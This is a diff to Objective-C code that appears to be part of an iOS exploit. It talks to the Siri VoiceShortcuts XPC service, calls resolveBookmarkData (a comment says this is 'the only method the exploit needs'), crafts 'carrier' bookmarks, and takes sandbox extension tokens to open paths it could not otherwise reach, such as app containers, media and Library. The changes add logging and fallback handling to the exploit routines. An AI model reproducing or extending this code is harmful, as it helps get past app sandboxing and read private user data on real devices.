@@ -348,26 +348,41 @@ NSDictionary *hd_connect(void) {
     [gConn resume];
     L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
 
-    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-        L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
-    }];
-
-    // Harness control first. If this does not reply, nothing below it means anything.
     __block NSNumber *count = nil;
     __block NSString *cerr = nil;
+    __block BOOL transportError = NO;
+    __block NSString *transportMessage = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+        L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
+        transportError = YES;
+        transportMessage = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code, e.localizedDescription ?: @""];
+        dispatch_semaphore_signal(sem);
+    }];
+
+    // Harness control first. A transport error means the connection is unusable;
+    // a mere timeout from getVoiceShortcuts is logged but resolveBookmarkData is
+    // still attempted (it is the only method the exploit needs).
     [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
         if (shortcuts) count = @(shortcuts.count);
         if (error) cerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
         dispatch_semaphore_signal(sem);
     }];
-    BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
-    if (timedOut) {
-        L(@"CONTROL getVoiceShortcuts -> NO REPLY within 8s");
+    BOOL nodeadline = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 6 * NSEC_PER_SEC)) != 0;
+    if (transportError) {
+        L(@"CONTROL transport error: %@", transportMessage ?: @"?");
+        atomic_store(&gConnDead, YES);
         [lock unlock];
         return @{ @"ok": @NO, @"protocolReal": @(real != nil),
-                  @"control": @"no reply within 8s",
-                  @"error": @"harness control did not reply" };
+                  @"control": @"transport error",
+                  @"error": transportMessage ?: @"XPC transport error" };
+    }
+    if (nodeadline) {
+        L(@"CONTROL getVoiceShortcuts -> NO REPLY within 6s (continuing with resolveBookmarkData)");
+        [lock unlock];
+        return @{ @"ok": @YES, @"protocolReal": @(real != nil),
+                  @"control": @"no reply (continuing)",
+                  @"shortcutCount": @(-1) };
     }
     L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
     [lock unlock];
@@ -1472,21 +1487,24 @@ static BOOL HdCarrier(NSData **outBM, NSString **outBlob) {
         if (![candidates containsObject:full]) [candidates addObject:full];
     }
 
+    NSString *lastErr = nil;
     for (NSString *candidate in candidates) {
         NSString *e = nil;
         NSData *b = BookmarkFor(candidate, &e);
-        if (!b.length) continue;
+        if (!b.length) { lastErr = [NSString stringWithFormat:@"bookmark %@: %@", candidate.lastPathComponent, e ?: @"failed"]; continue; }
         NSString *blob = nil;
-        if (!HdExtractCarrierBlob(b, &blob)) continue;
+        if (!HdExtractCarrierBlob(b, &blob)) { lastErr = [NSString stringWithFormat:@"no fp identifier in %@", candidate.lastPathComponent]; continue; }
 
         [lock lock];
         cachedBM = b;
         cachedBlob = blob;
         [lock unlock];
+        L(@"hd_carrier: found %@ (blob %lu chars)", candidate.lastPathComponent, (unsigned long)blob.length);
         if (outBM) *outBM = cachedBM;
         if (outBlob) *outBlob = cachedBlob;
         return YES;
     }
+    L(@"hd_carrier: no carrier bookmark (%@)", lastErr ?: @"no candidates");
     return NO;
 }
 
@@ -1504,9 +1522,14 @@ static NSDictionary *HdGrantFromBookmark(NSData *bm, NSString *route, NSString *
     NSArray<NSNumber *> *handles = [r[@"handles"] isKindOfClass:NSArray.class]
         ? r[@"handles"] : @[];
     if (![r[@"ok"] boolValue] || handles.count == 0) {
+        NSString *e = r[@"error"] ?: @"resolve failed";
+        L(@"hd_grant(%@): resolve failed: %@", route ?: @"?", e);
         return @{ @"ok": @NO, @"handle": @(-1), @"route": route ?: @"",
-                  @"error": r[@"error"] ?: @"resolve failed" };
+                  @"error": e };
     }
+    L(@"hd_grant(%@): resolved %@ token=%@ (%lu B) handles=%lu", route ?: @"?",
+      r[@"url"] ?: @"?", r[@"tokenClass"] ?: @"?", (unsigned long)[handles count],
+      (unsigned long)handles.count);
 
     NSString *resolvedRaw = [r[@"url"] isKindOfClass:NSString.class] ? r[@"url"] : @"";
     NSString *resolved = resolvedRaw.length
@@ -1517,12 +1540,14 @@ static NSDictionary *HdGrantFromBookmark(NSData *bm, NSString *route, NSString *
     // tokens are scoped to something else and must not be kept.
     if (resolved.length && ![resolved isEqualToString:canonical]) {
         ReleaseTokenList(handles);
+        L(@"hd_grant(%@): url mismatch resolved=%@ want=%@", route ?: @"?", resolved, canonical);
         return @{ @"ok": @NO, @"handle": @(-1), @"route": route ?: @"",
                   @"error": [NSString stringWithFormat:@"resolved %@ != %@", resolved, canonical] };
     }
 
     if (!HdPathAccessible(canonical)) {
         ReleaseTokenList(handles);
+        L(@"hd_grant(%@): token consumed but target still inaccessible: %@", route ?: @"?", canonical);
         return @{ @"ok": @NO, @"handle": @(-1), @"route": route ?: @"",
                   @"error": @"grant did not open target path" };
     }
@@ -1673,19 +1698,35 @@ NSDictionary *hd_grant_access(NSString *path) {
     NSDictionary *last = nil;
     if (isContainers || isMedia) {
         last = HdPhotosRoute(canonical);
-        if ([last[@"ok"] boolValue]) return last;
+        if ([last[@"ok"] boolValue]) {
+            L(@"hd_grant_access: %@ -> %@ handle=%@", canonical, last[@"route"], last[@"handle"]);
+            return last;
+        }
         NSDictionary *direct = HdDirectRoute(canonical);
-        if ([direct[@"ok"] boolValue]) return direct;
+        if ([direct[@"ok"] boolValue]) {
+            L(@"hd_grant_access: %@ -> direct handle=%@", canonical, direct[@"handle"]);
+            return direct;
+        }
+        L(@"hd_grant_access: %@ FAILED: %@", canonical, last[@"error"] ?: @"unknown");
         return last;
     }
     if (isLibrary) {
         last = HdFidRoute(canonical);
-        if ([last[@"ok"] boolValue]) return last;
+        if ([last[@"ok"] boolValue]) {
+            L(@"hd_grant_access: %@ -> fid handle=%@", canonical, last[@"handle"]);
+            return last;
+        }
         NSDictionary *direct = HdDirectRoute(canonical);
-        if ([direct[@"ok"] boolValue]) return direct;
+        if ([direct[@"ok"] boolValue]) {
+            L(@"hd_grant_access: %@ -> direct handle=%@", canonical, direct[@"handle"]);
+            return direct;
+        }
+        L(@"hd_grant_access: %@ FAILED: %@", canonical, last[@"error"] ?: @"unknown");
         return last;
     }
     last = HdDirectRoute(canonical);
+    L(@"hd_grant_access: %@ -> direct %@ %@", canonical,
+      [last[@"ok"] boolValue] ? @"ok" : @"FAILED", last[@"error"] ?: @"");
     return last;
 }
 
